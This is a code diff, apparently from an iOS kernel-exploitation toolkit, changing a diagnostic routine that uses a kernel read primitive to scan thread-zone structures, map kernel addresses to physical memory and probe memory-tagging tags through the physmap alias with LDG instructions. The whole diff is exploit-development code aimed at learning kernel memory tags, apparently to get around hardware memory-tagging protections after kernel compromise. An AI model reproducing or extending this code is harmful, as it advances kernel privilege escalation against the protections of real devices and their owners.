@@ -4932,6 +4932,9 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     uint64_t selfTask = task_self();
     uint32_t chosenOff = 0;
     int headCands = 0;
+    uint32_t nearOff[4] = {0, 0, 0, 0};
+    uint32_t nearIdx[4] = {0, 0, 0, 0};
+    int nearCnt = 0;
     uint64_t headElem = 0, tailElem = 0;
     if (selfTask && krw_thread_zone_elemsize) {
         uint32_t candOffs[129];
@@ -4945,7 +4948,19 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             uint64_t vN = kread64(selfTask + off);
             uint64_t eN = vN ? rc_canonical_from_raw44(vN) : 0;
             uint64_t candN = (eN > off_thread_task_threads_next) ? eN - off_thread_task_threads_next : 0;
-            if (!candN || !rc_threads_elem_aligned(candN, NULL)) continue;
+            if (!candN) continue;
+            uint64_t paN = 0;
+            if (!rc_pa_for_canon(candN, &paN)) continue;
+            uint64_t poN = paN & 0x3fffULL;
+            if (poN < krw_thread_zone_hdr ||
+                ((poN - krw_thread_zone_hdr) % krw_thread_zone_elemsize) != 0 ||
+                ((poN - krw_thread_zone_hdr) / krw_thread_zone_elemsize) >= krw_thread_zone_epp)
+                continue;
+            if (nearCnt < 4) {
+                nearOff[nearCnt] = off;
+                nearIdx[nearCnt] = (uint32_t)((poN - krw_thread_zone_hdr) / krw_thread_zone_elemsize);
+            }
+            nearCnt++;
             uint64_t vP = kread64(selfTask + off + 8);
             uint64_t eP = vP ? rc_canonical_from_raw44(vP) : 0;
             uint64_t candP = (eP > off_thread_task_threads_next) ? eP - off_thread_task_threads_next : 0;
@@ -4973,6 +4988,11 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
         }
     }
     printf("[td] d1b headOff=%x cands=%d\n", chosenOff, headCands);
+    fflush(stdout);
+    usleep(30000);
+    printf("[td] d1c near=%d o0=%x/%u o1=%x/%u o2=%x/%u o3=%x/%u\n",
+           nearCnt, nearOff[0], nearIdx[0], nearOff[1], nearIdx[1],
+           nearOff[2], nearIdx[2], nearOff[3], nearIdx[3]);
     fflush(stdout);
     usleep(30000);
 
@@ -5059,26 +5079,28 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     fflush(stdout);
     usleep(30000);
 
-    // LDG tag-read probes (see krw_ldg_tag): decide whether EL0
-    // LDG can read granule tags via the physmap alias. Control =
-    // task_self page (untagged zone -> expected tag 0).
-    int ldgTroOk = 0, ldgHeadOk = 0, ldgCtlOk = 0;
-    uint8_t ldgTro = 0, ldgHead = 0, ldgCtl = 0;
+    // LDG probes v2: per-probe execution + fault-signal capture.
+    // v1 cached "unavailable" after the tro fault, so ctl/head
+    // ok=0 may have meant never-executed. usr control (LDG on a
+    // stack address) separates EL0 instruction availability from
+    // physmap-VA problems. sig: -1 PA lookup failed, -2 no probe.
+    int ldgUsrOk = 0, ldgCtlOk = 0, ldgTroOk = 0;
+    uint8_t ldgUsr = 0, ldgCtl = 0, ldgTro = 0;
+    int ldgUsrSig = 0, ldgCtlSig = 0, ldgTroSig = 0;
     uint64_t physBase = krw_physmap_base();
-    if (physOk && physBase && havePA)
-        ldgTroOk = krw_ldg_tag(physBase + troPA, &ldgTro) ? 1 : 0;
-    if (physOk && physBase && samples[0].elemCanon) {
-        uint64_t hpa = 0;
-        if (rc_pa_for_canon(samples[0].elemCanon, &hpa))
-            ldgHeadOk = krw_ldg_tag(physBase + hpa, &ldgHead) ? 1 : 0;
-    }
+    ldgUsrOk = krw_ldg_tag_probe((uint64_t)&ldgUsrOk, &ldgUsr, &ldgUsrSig) ? 1 : 0;
     if (physOk && physBase && selfTask) {
         uint64_t cpa = 0;
         if (rc_pa_for_canon(selfTask, &cpa))
-            ldgCtlOk = krw_ldg_tag(physBase + cpa, &ldgCtl) ? 1 : 0;
-    }
-    printf("[td] ld tro=%d/%u head=%d/%u ctl=%d/%u\n",
-           ldgTroOk, ldgTro, ldgHeadOk, ldgHead, ldgCtlOk, ldgCtl);
+            ldgCtlOk = krw_ldg_tag_probe(physBase + cpa, &ldgCtl, &ldgCtlSig) ? 1 : 0;
+        else ldgCtlSig = -1;
+    } else ldgCtlSig = -2;
+    if (physOk && physBase && havePA)
+        ldgTroOk = krw_ldg_tag_probe(physBase + troPA, &ldgTro, &ldgTroSig) ? 1 : 0;
+    else ldgTroSig = -2;
+    printf("[td] ld usr=%d/%u/%d ctl=%d/%u/%d tro=%d/%u/%d\n",
+           ldgUsrOk, ldgUsr, ldgUsrSig, ldgCtlOk, ldgCtl, ldgCtlSig,
+           ldgTroOk, ldgTro, ldgTroSig);
     fflush(stdout);
     usleep(30000);
     {
@@ -5087,8 +5109,9 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             NSString *path = [docDir2 stringByAppendingPathComponent:@"trodiag.txt"];
             FILE *tf = fopen(path.UTF8String, "a");
             if (tf) {
-                fprintf(tf, "ldg tro ok=%d tag=%u head ok=%d tag=%u ctl ok=%d tag=%u\n",
-                        ldgTroOk, ldgTro, ldgHeadOk, ldgHead, ldgCtlOk, ldgCtl);
+                fprintf(tf, "ldg2 usr ok=%d tag=%u sig=%d ctl ok=%d tag=%u sig=%d tro ok=%d tag=%u sig=%d\n",
+                        ldgUsrOk, ldgUsr, ldgUsrSig, ldgCtlOk, ldgCtl, ldgCtlSig,
+                        ldgTroOk, ldgTro, ldgTroSig);
                 fclose(tf);
             }
         }
@@ -5120,6 +5143,9 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                 fprintf(tf, "headOff=%x headCands=%d cfgOff=%x ttNext=%x\n",
                         chosenOff, headCands, off_task_threads_next,
                         off_thread_task_threads_next);
+                fprintf(tf, "scanNear cnt=%d off0=%x/%u off1=%x/%u off2=%x/%u off3=%x/%u\n",
+                        nearCnt, nearOff[0], nearIdx[0], nearOff[1], nearIdx[1],
+                        nearOff[2], nearIdx[2], nearOff[3], nearIdx[3]);
                 for (int i = 0; i < 3; i++)
                     fprintf(tf, "sample %s raw=%llx want=%u plain=%d pa=%llx elemCanon=%llx\n",
                             samples[i].label, (unsigned long long)samples[i].raw,
